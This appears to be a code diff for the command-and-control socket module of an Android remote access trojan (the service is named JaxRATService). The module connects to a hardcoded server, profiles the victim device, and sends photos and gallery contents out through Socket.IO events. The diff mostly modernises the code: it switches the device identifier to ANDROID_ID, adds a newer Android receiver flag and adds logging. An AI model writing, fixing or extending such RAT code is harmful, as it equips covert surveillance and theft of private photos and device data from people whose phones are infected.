@@ -1,46 +1,63 @@
 package com.ezax.agent;
 
+import android.app.ActivityManager;
 import android.content.Context;
 import android.content.Intent;
 import android.content.IntentFilter;
 import android.os.BatteryManager;
 import android.os.Build;
+import android.provider.Settings;
 import android.util.Log;
-import io.socket.client.IO;
-import io.socket.client.Socket;
-import io.socket.emitter.Emitter;
+
 import org.json.JSONObject;
+
 import java.net.URISyntaxException;
 import java.util.Locale;
 
+import io.socket.client.IO;
+import io.socket.client.Socket;
+import io.socket.emitter.Emitter;
+
 public class SocketManager {
     private static Socket mSocket;
-    private static final String SERVER_URL = "http://192.168.1.27:5000"; 
+    private static final String SERVER_URL = "http://192.168.1.27:5000";
 
     public static void connect(final JaxRATService service) {
         try {
             mSocket = IO.socket(SERVER_URL);
-            
+
             mSocket.on(Socket.EVENT_CONNECT, new Emitter.Listener() {
                 @Override
                 public void call(Object... args) {
                     try {
                         JSONObject deviceInfo = new JSONObject();
-                        deviceInfo.put("device_id", "HP-" + Build.SERIAL.substring(0, Math.min(Build.SERIAL.length(), 6)));
+
+                        String androidId = Settings.Secure.getString(service.getContentResolver(), Settings.Secure.ANDROID_ID);
+                        if (androidId == null || androidId.isEmpty()) androidId = "unknown";
+                        deviceInfo.put("device_id", "HP-" + androidId.substring(0, Math.min(androidId.length(), 8)));
                         deviceInfo.put("device_name", Build.MANUFACTURER + " " + Build.MODEL);
                         deviceInfo.put("android_version", Build.VERSION.RELEASE);
-                        deviceInfo.put("country", new Locale("", Locale.getDefault().getCountry()).getDisplayCountry());
-                        
+                        deviceInfo.put("country", Locale.getDefault().getCountry());
+
                         IntentFilter ifilter = new IntentFilter(Intent.ACTION_BATTERY_CHANGED);
-                        Intent batteryStatus = service.registerReceiver(null, ifilter);
+                        Intent batteryStatus;
+                        if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
+                            batteryStatus = service.registerReceiver(null, ifilter, Context.RECEIVER_NOT_EXPORTED);
+                        } else {
+                            batteryStatus = service.registerReceiver(null, ifilter);
+                        }
+
                         int level = batteryStatus != null ? batteryStatus.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) : 0;
                         deviceInfo.put("battery", level);
-                        
+
                         long totalRam = getTotalRAM(service);
                         deviceInfo.put("ram", totalRam + "GB");
-                        
+
+                        Log.d("JXR_SOCKET", "device_connect payload: " + deviceInfo.toString());
                         mSocket.emit("device_connect", deviceInfo);
-                    } catch (Exception e) { }
+                    } catch (Exception e) {
+                        Log.e("JXR_SOCKET", "device_connect error", e);
+                    }
                 }
             });
 
@@ -54,12 +71,14 @@ public class SocketManager {
             });
 
             mSocket.connect();
-        } catch (URISyntaxException e) { Log.e("JXR_SOCKET", "URL Error", e); }
+        } catch (URISyntaxException e) {
+            Log.e("JXR_SOCKET", "URL Error", e);
+        }
     }
 
     private static long getTotalRAM(Context context) {
-        android.app.ActivityManager actManager = (android.app.ActivityManager) context.getSystemService(Context.ACTIVITY_SERVICE);
-        android.app.ActivityManager.MemoryInfo memInfo = new android.app.ActivityManager.MemoryInfo();
+        ActivityManager actManager = (ActivityManager) context.getSystemService(Context.ACTIVITY_SERVICE);
+        ActivityManager.MemoryInfo memInfo = new ActivityManager.MemoryInfo();
         actManager.getMemoryInfo(memInfo);
         return memInfo.totalMem / (1024 * 1024 * 1024);
     }
@@ -72,14 +91,14 @@ public class SocketManager {
         if (mSocket != null) mSocket.emit("kirim_foto_ke_web", fotoData);
     }
 
-    // TAMBAHAN BARU BUAT GALERI
     public static void emitGaleri(JSONObject galeriData) {
         if (mSocket != null) mSocket.emit("kirim_galeri_ke_web", galeriData);
     }
 
     public static void emitLockEvent(String eventName, JSONObject data) {
-    if (mSocket != null) mSocket.emit(eventName, data);
+        if (mSocket != null) mSocket.emit(eventName, data);
     }
+
     public static void disconnect() {
         if (mSocket != null) { mSocket.disconnect(); mSocket.off(); }
     }
